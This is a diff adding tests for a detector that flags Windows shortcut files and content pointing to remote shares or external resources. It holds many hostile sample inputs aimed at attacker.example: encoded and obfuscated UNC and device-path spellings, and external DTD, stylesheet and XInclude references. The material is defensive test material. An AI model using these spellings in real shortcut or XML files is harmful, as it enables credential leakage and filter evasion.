@@ -517,6 +517,68 @@ test.describe('shortcuts that come down on Windows', () => {
     expect(['a.txt', 'lnk', 'desktop.ini.txt'].some(isShortcutName)).toBe(false);
   });
 
+  test('a shortcut is held back under a bare ending, encoded names and other device paths too', () => {
+    expect(['.scf', '.url', '.LNK', '.library-ms', 'autorun.inf', 'a.theme', 'a.appref-ms'].every(isShortcutName)).toBe(true);
+    expect(['.local', 'setup.inf', 'a.cpl'].some(isShortcutName)).toBe(false);
+    const elsewhere = [
+      '<url>&#92;&#92;attacker.example&#92;s</url>',
+      '<url>&#x5C;&#x5c;attacker.example&#x5C;s</url>',
+      '<url>\\<![CDATA[\\attacker.example\\s]]></url>',
+      '<url>\\<!-- a -->\\attacker.example\\s</url>',
+      '<!DOCTYPE a [<!ENTITY b "\\">]><url>&b;&b;attacker.example&b;s</url>',
+      'IconFile=\\\\.\\Global\\UNC\\attacker.example\\s\\i.ico',
+      'IconFile=//?/GLOBAL??/UNC/attacker.example/s/i.ico',
+    ];
+    const here = [
+      'IconFile=\\\\?\\Volume{01234567-89ab-cdef-0123-456789abcdef}\\icons\\a.ico',
+      '\\\\?\\usb#vid_04e8&pid_6860#1234\\Phone',
+      'IconFile=\\\\.\\C:\\icons\\a.ico',
+      '<name>Caf&#233; &#x26; more</name>',
+    ];
+    for (const text of elsewhere) expect(pointsElsewhere(Buffer.from(text, 'utf8')), text).toBe(true);
+    for (const text of here) expect(pointsElsewhere(Buffer.from(text, 'utf8')), text).toBe(false);
+  });
+
+  test('every spelling of a device path, and whatever brings text in from outside, is held back', () => {
+    const table: [string, boolean][] = [
+      // A share, behind each prefix Windows knows.
+      ['\\\\?\\UNC\\attacker.example\\s', true],
+      ['\\\\.\\UNC\\attacker.example\\s', true],
+      ['\\??\\UNC\\attacker.example\\s', true],
+      ['//?/UNC/attacker.example/s', true],
+      ['\\/.\\UNC/attacker.example/s', true],
+      ['\\\\?\\GLOBAL\\UNC\\attacker.example\\s', true],
+      ['\\??\\Global\\UNC\\attacker.example\\s', true],
+      ['\\DosDevices\\UNC\\attacker.example\\s', true],
+      ['\\GLOBAL??\\UNC\\attacker.example\\s', true],
+      ['\\\\?\\GLOBALROOT\\??\\UNC\\attacker.example\\s', true],
+      ['\\\\?\\GLOBALROOT\\Device\\Mup\\attacker.example\\s', true],
+      ['\\Device\\Mup\\attacker.example\\s', true],
+      ['\\Device\\LanmanRedirector\\;Z:0001\\attacker.example\\s', true],
+      ['\\Device\\WebDavRedirector\\attacker.example\\s', true],
+      ['\\\\.\\Mup\\attacker.example\\s', true],
+      ['\\\\?\\LanmanRedirector\\attacker.example\\s', true],
+      ['\\\\.\\C:\\..\\UNC\\attacker.example\\s', true],
+      // This computer.
+      ['\\\\?\\C:\\icons\\a.ico', false],
+      ['\\??\\C:\\icons\\a.ico', false],
+      ['\\DosDevices\\C:\\icons\\a.ico', false],
+      ['\\\\?\\Volume{01234567-89ab-cdef-0123-456789abcdef}\\a.ico', false],
+      ['\\??\\UNC\\localhost\\c$\\a.ico', false],
+      ['\\\\?\\UNC\\wsl.localhost\\Ubuntu\\a.ico', false],
+      ['C:\\Program Files\\Device Tools\\a.ico', false],
+      // XML.
+      ['<!DOCTYPE a SYSTEM "http://attacker.example/x.dtd"><url>C:\\a</url>', true],
+      ['<?xml-stylesheet href="http://attacker.example/x.xsl"?><url>C:\\a</url>', true],
+      ['<a xsi:schemaLocation="x http://attacker.example/x.xsd"/>', true],
+      ['<xi:include href="http://attacker.example/x.xml"/>', true],
+      ['<url xmlns="x">https://attacker.example/dav</url>', true],
+      ['<ns:url>https://attacker.example/dav</ns:url>', true],
+      ['<?xml version="1.0"?><libraryDescription xmlns="http://schemas.microsoft.com/windows/2009/library"><url>C:\\a</url></libraryDescription>', false],
+    ];
+    for (const [text, held] of table) expect(pointsElsewhere(Buffer.from(text, 'utf8')), text).toBe(held);
+  });
+
   test('a .lnk to a local drive may carry the share its own computer had there, and nothing else', () => {
     const link = (localPath: string) => {
       const header = Buffer.alloc(0x4c);
